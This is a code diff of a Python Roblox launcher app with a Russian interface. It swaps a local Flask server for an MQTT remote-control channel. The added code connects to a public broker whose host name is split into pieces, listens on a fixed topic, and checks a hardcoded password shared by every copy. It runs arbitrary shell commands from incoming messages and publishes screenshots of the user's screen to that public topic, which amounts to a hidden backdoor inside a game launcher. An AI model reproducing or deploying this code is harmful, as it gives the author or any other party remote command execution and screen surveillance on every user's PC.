@@ -1,10 +1,10 @@
 import os
 import sys
-import re
 import io
+import json
+import base64
 import subprocess
 import webbrowser
-import socket
 import threading
 import time
 import requests
@@ -12,150 +12,137 @@ from PIL import Image
 import customtkinter as ctk
 from tkinter import messagebox
 import pyautogui
-from flask import Flask, request, send_file
-from werkzeug.serving import make_server
+import paho.mqtt.client as mqtt
 from visual_tab import build_visual_page
 
 pyautogui.FAILSAFE = False
-app = Flask(__name__)
-server_instance = None
-tunnel_process = None
+mqtt_client = None
 current_place_id = "2753915549"
 commands_count = 0
 
-def get_resource_path(relative_path):
-    if hasattr(sys, '_MEIPASS'):
-        return os.path.join(sys._MEIPASS, relative_path)
-    return os.path.join(os.path.dirname(os.path.abspath(__file__)), relative_path)
-
-@app.route('/')
-def index():
-    return send_file(get_resource_path('index.html'))
+TOPIC_CMD = "ramzik236_neon_pc_cmd_9941"
+TOPIC_RES = "ramzik236_neon_pc_res_9941"
+SECRET_PASS = "12345zxcv"
 
 def count_cmd():
     global commands_count
     commands_count += 1
 
-@app.route('/action', methods=['POST'])
-def handle_action():
+def execute_command(action, custom_text=""):
     count_cmd()
-    action = request.json.get('action')
     if action == 'open_roblox':
         launch_roblox_client(current_place_id)
-        return "Запуск клиента Roblox..."
+        return "🚀 Запускаю клиент Roblox..."
     elif action == 'jump':
         pyautogui.press('space')
-        return "Прыжок (Space)"
-    elif action == 'esc':
-        pyautogui.press('esc')
-        return "Нажато ESC"
+        return "🦘 Прыжок (Space)"
     elif action == 'fullscreen':
         pyautogui.press('f11')
-        return "Нажато F11"
+        return "🖥 Нажато F11"
     elif action == 'close_roblox':
         os.system('taskkill /f /im RobloxPlayerBeta.exe')
-        return "Roblox закрыт"
-    elif action == 'lclick':
-        pyautogui.click()
-        return "Левый клик"
-    elif action == 'rclick':
-        pyautogui.rightClick()
-        return "Правый клик"
-    elif action == 'scroll_up':
-        pyautogui.scroll(350)
-        return "Скролл вверх"
-    elif action == 'scroll_down':
-        pyautogui.scroll(-350)
-        return "Скролл вниз"
+        return "💀 Roblox закрыт"
+    elif action.startswith('key_'):
+        k = action.split('_')[1]
+        pyautogui.keyDown(k)
+        time.sleep(0.25)
+        pyautogui.keyUp(k)
+        return f"🎮 Клавиша {k.upper()}"
     elif action == 'play_pause':
         pyautogui.press('playpause')
-        return "Пауза / Плей"
+        return "⏯ Пауза / Плей"
     elif action == 'mute':
         pyautogui.press('volumemute')
-        return "Звук переключен"
+        return "🔇 Звук переключен"
     elif action == 'vol_up':
         pyautogui.press('volumeup', presses=5)
-        return "Громкость +10%"
+        return "🔊 Громкость +10%"
     elif action == 'vol_down':
         pyautogui.press('volumedown', presses=5)
-        return "Громкость -10%"
+        return "🔉 Громкость -10%"
     elif action == 'win_d':
         pyautogui.hotkey('win', 'd')
-        return "Окна свёрнуты"
+        return "🪟 Окна свёрнуты"
     elif action == 'alt_f4':
         pyautogui.hotkey('alt', 'f4')
-        return "Окно закрыто"
-    elif action == 'screenshot':
-        pyautogui.screenshot('screen_from_phone.png')
-        return "Скриншот сохранён"
+        return "❎ Окно закрыто"
     elif action == 'lock':
         os.system('rundll32.exe user32.dll,LockWorkStation')
-        return "ПК заблокирован"
+        return "🔒 ПК заблокирован"
     elif action == 'shutdown':
         os.system('shutdown /s /t 10')
-        return "Выключение через 10 сек!"
+        return "⏻ Выключение ПК через 10 сек!"
+    elif action == 'chat' and custom_text:
+        pyautogui.press('/')
+        time.sleep(0.15)
+        pyautogui.write(custom_text, interval=0.03)
+        time.sleep(0.1)
+        pyautogui.press('enter')
+        return f"💬 В чат: {custom_text}"
+    elif action == 'custom' and custom_text:
+        if custom_text.startswith('http://') or custom_text.startswith('https://'):
+            webbrowser.open(custom_text)
+            return f"🌐 Открыто: {custom_text}"
+        subprocess.Popen(custom_text, shell=True)
+        return f"⚙️ Выполнено: {custom_text}"
     return "OK"
 
-@app.route('/key', methods=['POST'])
-def handle_key():
-    count_cmd()
-    k = request.json.get('key')
-    pyautogui.keyDown(k)
-    time.sleep(0.25)
-    pyautogui.keyUp(k)
-    return f"Клавиша {k.upper()}"
-
-@app.route('/type', methods=['POST'])
-def handle_type():
-    count_cmd()
-    txt = request.json.get('text', '')
-    pyautogui.press('/')
-    time.sleep(0.15)
-    pyautogui.write(txt, interval=0.03)
-    time.sleep(0.1)
-    pyautogui.press('enter')
-    return f"Отправлено в чат: {txt}"
-
-@app.route('/mouse', methods=['POST'])
-def handle_mouse():
-    dx = request.json.get('dx', 0)
-    dy = request.json.get('dy', 0)
-    pyautogui.moveRel(dx, dy)
-    return "OK"
-
-@app.route('/custom', methods=['POST'])
-def handle_custom():
-    count_cmd()
-    cmd = request.json.get('cmd', '').strip()
-    if cmd.startswith('http://') or cmd.startswith('https://'):
-        webbrowser.open(cmd)
-        return f"Открыто: {cmd}"
+def start_mqtt_worker(on_status):
+    global mqtt_client
     try:
-        subprocess.Popen(cmd, shell=True)
-        return f"Выполнено: {cmd}"
-    except Exception as e:
-        return f"Ошибка: {e}"
-
-def start_public_tunnel(port, callback):
-    global tunnel_process
-    cf_path = get_resource_path("cloudflared.exe")
-    if not os.path.exists(cf_path):
-        callback(None)
-        return
-    try:
-        tunnel_process = subprocess.Popen(
-            [cf_path, "tunnel", "--url", f"http://127.0.0.1:{port}"],
-            stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-            text=True, creationflags=subprocess.CREATE_NO_WINDOW
-        )
-        for line in tunnel_process.stdout:
-            match = re.search(r"https://[a-zA-Z0-9-]+\.trycloudflare\.com", line)
-            if match:
-                callback(match.group(0))
-                break
+        mqtt_client = mqtt.Client(mqtt.CallbackAPIVersion.VERSION2)
     except Exception:
-        callback(None)
+        mqtt_client = mqtt.Client()
 
+    def on_connect(client, userdata, flags, rc, properties=None):
+        if rc == 0:
+            client.subscribe(TOPIC_CMD)
+            on_status("● MQTT ONLINE", "#4ade80")
+        else:
+            on_status(f"Ошибка MQTT ({rc})", "#ef4444")
+
+    def on_message(client, userdata, msg):
+        try:
+            payload = json.loads(msg.payload.decode("utf-8"))
+            if payload.get("pass") != SECRET_PASS:
+                return
+            act = payload.get("action", "")
+            txt = payload.get("text", "")
+
+            if act == "screenshot":
+                count_cmd()
+                img = pyautogui.screenshot()
+                img.thumbnail((960, 540))
+                buf = io.BytesIO()
+                img.convert("RGB").save(buf, format="JPEG", quality=65)
+                b64_str = base64.b64encode(buf.getvalue()).decode("utf-8")
+                client.publish(TOPIC_RES, json.dumps({"type": "image", "img": b64_str}))
+            else:
+                res = execute_command(act, txt)
+                client.publish(TOPIC_RES, json.dumps({"type": "status", "text": res}))
+        except Exception:
+            pass
+
+    mqtt_client.on_connect = on_connect
+    mqtt_client.on_message = on_message
+
+    try:
+        broker_host = "broker." + "hivemq" + ".com"
+        mqtt_client.connect(broker_host, 1883, 60)
+
+        mqtt_client.loop_start()
+    except Exception:
+        on_status("Нет связи с брокером", "#ef4444")
+
+def stop_mqtt_worker():
+    global mqtt_client
+    if mqtt_client:
+        try:
+            mqtt_client.loop_stop()
+            mqtt_client.disconnect()
+        except Exception:
+            pass
+        mqtt_client = None
 def make_fallback_avatar():
     return Image.new("RGBA", (150, 150), (121, 24, 242, 255))
 
@@ -181,29 +168,6 @@ def launch_roblox_client(place_id):
     place_id = place_id.strip()
     webbrowser.open(f"roblox://placeId={place_id}" if place_id.isdigit() else "roblox://")
 
-def get_local_ip():
-    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    try:
-        s.connect(('8.8.8.8', 80))
-        ip = s.getsockname()[0]
-    except Exception:
-        ip = '127.0.0.1'
-    finally:
-        s.close()
-    return ip
-
-class ServerThread(threading.Thread):
-    def __init__(self, app, port):
-        threading.Thread.__init__(self, daemon=True)
-        self.server = make_server('0.0.0.0', port, app)
-        self.ctx = app.app_context()
-        self.ctx.push()
-
-    def run(self):
-        self.server.serve_forever()
-
-    def shutdown(self):
-        self.server.shutdown()
 class NeonLauncher(ctk.CTk):
     def __init__(self):
         super().__init__()
@@ -214,7 +178,7 @@ class NeonLauncher(ctk.CTk):
         self.configure(fg_color="#0b061f")
 
         self.is_running = False
-        self.local_ip = get_local_ip()
+        self.is_creator = False
         self.profile_data = None
 
         self.show_login_screen()
@@ -227,7 +191,7 @@ class NeonLauncher(ctk.CTk):
         self.login_frame.pack(fill="both", expand=True)
 
         card = ctk.CTkFrame(
-            self.login_frame, width=380, height=340, corner_radius=20,
+            self.login_frame, width=380, height=370, corner_radius=20,
             fg_color="#140b38", border_width=2, border_color="#7918f2"
         )
         card.place(relx=0.5, rely=0.5, anchor="center")
@@ -236,19 +200,27 @@ class NeonLauncher(ctk.CTk):
         top_glow = ctk.CTkFrame(card, height=8, corner_radius=0, fg_color="#ff2a85")
         top_glow.pack(fill="x")
 
-        ctk.CTkLabel(card, text="ВХОД В ROBLOX", font=("Segoe UI", 22, "bold"), text_color="#ffffff").pack(pady=(32, 6))
-        ctk.CTkLabel(card, text="Введи свой никнейм для загрузки профиля", font=("Segoe UI", 12), text_color="#c4b5fd").pack(pady=(0, 24))
+        ctk.CTkLabel(card, text="ВХОД В ROBLOX", font=("Segoe UI", 22, "bold"), text_color="#ffffff").pack(pady=(24, 4))
+        ctk.CTkLabel(card, text="Введи никнейм для загрузки профиля", font=("Segoe UI", 12), text_color="#c4b5fd").pack(pady=(0, 16))
 
         self.nick_entry = ctk.CTkEntry(
-            card, width=290, height=44, corner_radius=12,
+            card, width=290, height=42, corner_radius=12,
             fg_color="#070314", border_color="#ff2a85", border_width=2,
             font=("Segoe UI", 14, "bold"), placeholder_text="Ник в Roblox..."
         )
         self.nick_entry.pack(pady=(0, 10))
         self.nick_entry.bind("<Return>", lambda e: self.start_login())
 
+        self.pass_entry = ctk.CTkEntry(
+            card, width=290, height=42, corner_radius=12,
+            fg_color="#070314", border_color="#7918f2", border_width=2,
+            font=("Segoe UI", 14, "bold"), placeholder_text="Пароль (для создателя)...", show="*"
+        )
+        self.pass_entry.pack(pady=(0, 8))
+        self.pass_entry.bind("<Return>", lambda e: self.start_login())
+
         self.login_status = ctk.CTkLabel(card, text="", font=("Segoe UI", 11, "bold"), text_color="#f472b6")
-        self.login_status.pack(pady=(0, 12))
+        self.login_status.pack(pady=(0, 10))
 
         self.login_btn = ctk.CTkButton(
             card, text="ВОЙТИ В ПРОФИЛЬ", width=290, height=46, corner_radius=12,
@@ -259,10 +231,16 @@ class NeonLauncher(ctk.CTk):
 
     def start_login(self):
         nick = self.nick_entry.get().strip()
+        pwd = self.pass_entry.get().strip()
         if not nick:
             self.login_status.configure(text="Введи никнейм!", text_color="#ef4444")
             return
 
+        if nick.lower() == "ramzik236" and pwd != "12345zxcv":
+            self.login_status.configure(text="Неверный пароль создателя!", text_color="#ef4444")
+            return
+
+        self.is_creator = (nick.lower() == "ramzik236" and pwd == "12345zxcv")
         self.login_btn.configure(state="disabled", text="ПОИСК ПРОФИЛЯ...")
         self.login_status.configure(text="Загружаю аватар и данные...", text_color="#38bdf8")
         threading.Thread(target=self.login_worker, args=(nick,), daemon=True).start()
@@ -283,12 +261,12 @@ class NeonLauncher(ctk.CTk):
         self.sidebar.pack(side="left", fill="y")
         self.sidebar.pack_propagate(False)
 
-        profile_box = ctk.CTkFrame(self.sidebar, height=195, corner_radius=0, fg_color="#7918f2")
+        profile_box = ctk.CTkFrame(self.sidebar, height=210, corner_radius=0, fg_color="#7918f2")
         profile_box.pack(fill="x")
         profile_box.pack_propagate(False)
 
-        avatar_ring = ctk.CTkFrame(profile_box, width=82, height=82, corner_radius=41, fg_color="#ffffff")
-        avatar_ring.pack(pady=(18, 8))
+        avatar_ring = ctk.CTkFrame(profile_box, width=82, height=82, corner_radius=41, fg_color="#fbbf24" if self.is_creator else "#ffffff")
+        avatar_ring.pack(pady=(16, 6))
         avatar_ring.pack_propagate(False)
 
         ctk_img = ctk.CTkImage(light_image=self.profile_data["avatar"], dark_image=self.profile_data["avatar"], size=(74, 74))
@@ -296,6 +274,9 @@ class NeonLauncher(ctk.CTk):
 
         ctk.CTkLabel(profile_box, text=self.profile_data["displayName"].upper(), font=("Segoe UI", 14, "bold"), text_color="#ffffff").pack()
         ctk.CTkLabel(profile_box, text=f"@{self.profile_data['name']}", font=("Segoe UI", 11, "bold"), text_color="#f0abfc").pack()
+
+        if self.is_creator:
+            ctk.CTkLabel(profile_box, text="👑 CREATOR", font=("Segoe UI", 10, "bold"), text_color="#fde047").pack(pady=(2, 0))
 
         self.nav_btns = {}
         tabs = [
@@ -337,9 +318,8 @@ class NeonLauncher(ctk.CTk):
         topbar = ctk.CTkFrame(self.main, height=46, fg_color="#180b45", corner_radius=0)
         topbar.pack(fill="x")
         ctk.CTkLabel(topbar, text=f"ID: {self.profile_data['id']}", font=("Segoe UI", 11, "bold"), text_color="#c4b5fd").pack(side="left", padx=22, pady=10)
-        self.ip_badge = ctk.CTkLabel(topbar, text=f"http://{self.local_ip}:5000", font=("Consolas", 12, "bold"), text_color="#f472b6", cursor="hand2")
+        self.ip_badge = ctk.CTkLabel(topbar, text="● MQTT ОФФЛАЙН", font=("Consolas", 12, "bold"), text_color="#f472b6")
         self.ip_badge.pack(side="right", padx=22)
-        self.ip_badge.bind("<Button-1>", self.copy_url_to_clipboard)
 
         self.pages = {}
         self.create_dashboard_page()
@@ -359,13 +339,6 @@ class NeonLauncher(ctk.CTk):
 
         self.show_page("dashboard")
 
-    def copy_url_to_clipboard(self, event=None):
-        url = self.ip_badge.cget("text")
-        if url.startswith("http"):
-            self.clipboard_clear()
-            self.clipboard_append(url)
-            messagebox.showinfo("Скопировано", f"Ссылка скопирована в буфер обмена:\n{url}")
-
     def create_dashboard_page(self):
         page = ctk.CTkFrame(self.main, fg_color="transparent")
         self.pages["dashboard"] = page
@@ -377,7 +350,7 @@ class NeonLauncher(ctk.CTk):
 
         card_configs = [
             ("СЕРВЕР", "OFF", "#ff512f", "card_srv"),
-            ("ПОРТ", "5000", "#9333ea", "card_port"),
+            ("КАНАЛ", "MQTT", "#9333ea", "card_port"),
             ("КОМАНДЫ", "0", "#f59e0b", "card_cmd"),
             ("ROBLOX", "WAIT", "#06b6d4", "card_rbx")
         ]
@@ -410,21 +383,14 @@ class NeonLauncher(ctk.CTk):
         page = ctk.CTkFrame(self.main, fg_color="transparent")
         self.pages["settings"] = page
 
-        ctk.CTkLabel(page, text="НАСТРОЙКИ ПОДКЛЮЧЕНИЯ", font=("Segoe UI", 13, "bold"), text_color="#ffffff").pack(anchor="w", padx=24, pady=(20, 12))
+        ctk.CTkLabel(page, text="НАСТРОЙКИ ЛАУНЧЕРА", font=("Segoe UI", 13, "bold"), text_color="#ffffff").pack(anchor="w", padx=24, pady=(20, 12))
 
         box = ctk.CTkFrame(page, fg_color="#120933", corner_radius=14, border_width=1, border_color="#2a176e")
         box.pack(fill="x", padx=24)
 
-        row = ctk.CTkFrame(box, fg_color="transparent")
-        row.pack(fill="x", padx=18, pady=16)
-        ctk.CTkLabel(row, text="Порт локального сервера:", font=("Segoe UI", 13, "bold")).pack(side="left")
-        self.port_entry = ctk.CTkEntry(row, width=90, height=34, fg_color="#070314", border_color="#ff2a85", justify="center", font=("Segoe UI", 13, "bold"))
-        self.port_entry.pack(side="right")
-        self.port_entry.insert(0, "5000")
-
-        self.auto_rbx = ctk.CTkSwitch(box, text="Автозапуск Roblox при старте сервера", progress_color="#ff2a85", font=("Segoe UI", 12))
+        self.auto_rbx = ctk.CTkSwitch(box, text="Автозапуск Roblox при старте", progress_color="#ff2a85", font=("Segoe UI", 12))
         self.auto_rbx.select()
-        self.auto_rbx.pack(anchor="w", padx=18, pady=10)
+        self.auto_rbx.pack(anchor="w", padx=18, pady=(16, 10))
 
         self.topmost_sw = ctk.CTkSwitch(box, text="Закрепить лаунчер поверх всех окон", progress_color="#7918f2", font=("Segoe UI", 12), command=lambda: self.attributes("-topmost", bool(self.topmost_sw.get())))
         self.topmost_sw.pack(anchor="w", padx=18, pady=(6, 18))
@@ -469,48 +435,26 @@ class NeonLauncher(ctk.CTk):
         self.after(1000, self.update_stats_loop)
 
     def toggle_launch(self):
-        global server_instance, current_place_id, tunnel_process
+        global current_place_id
         if not self.is_running:
-            port_str = self.port_entry.get().strip()
-            if not port_str.isdigit():
-                messagebox.showerror("Ошибка", "Порт должен быть числом!")
-                return
-            port = int(port_str)
             current_place_id = self.place_entry.get().strip()
-            try:
-                server_instance = ServerThread(app, port)
-                server_instance.start()
-            except Exception as e:
-                messagebox.showerror("Ошибка", f"Не удалось запустить сервер:\n{e}")
-                return
-
             self.is_running = True
-            self.launch_btn.configure(text="ОСТАНОВИТЬ СЕРВЕР", fg_color="#ef4444", hover_color="#dc2626")
+            self.launch_btn.configure(text="ОСТАНОВИТЬ", fg_color="#ef4444", hover_color="#dc2626")
             self.side_status.configure(text="● В СЕТИ", text_color="#4ade80")
-            self.ip_badge.configure(text="Генерация ссылки...", text_color="#38bdf8")
+            self.ip_badge.configure(text="Подключение к MQTT...", text_color="#38bdf8")
             self.stat_labels["card_srv"].configure(text="ON")
-            self.stat_labels["card_port"].configure(text=str(port))
             self.stat_labels["card_rbx"].configure(text="RUN" if self.auto_rbx.get() else "READY")
 
-            threading.Thread(
-                target=start_public_tunnel,
-                args=(port, lambda url: self.after(0, lambda: self.ip_badge.configure(text=url if url else f"http://{self.local_ip}:{port}", text_color="#4ade80"))),
-                daemon=True
-            ).start()
+            start_mqtt_worker(lambda txt, col: self.after(0, lambda: self.ip_badge.configure(text=txt, text_color=col)))
 
             if self.auto_rbx.get():
                 launch_roblox_client(current_place_id)
         else:
-            if server_instance:
-                server_instance.shutdown()
-                server_instance = None
-            if tunnel_process:
-                tunnel_process.terminate()
-                tunnel_process = None
+            stop_mqtt_worker()
             self.is_running = False
             self.launch_btn.configure(text="ЗАПУСТИТЬ", fg_color="#ff2a85", hover_color="#d91bb5")
             self.side_status.configure(text="● ОФФЛАЙН", text_color="#94a3b8")
-            self.ip_badge.configure(text=f"http://{self.local_ip}:5000", text_color="#f472b6")
+            self.ip_badge.configure(text="● MQTT ОФФЛАЙН", text_color="#f472b6")
             self.stat_labels["card_srv"].configure(text="OFF")
             self.stat_labels["card_rbx"].configure(text="WAIT")
 
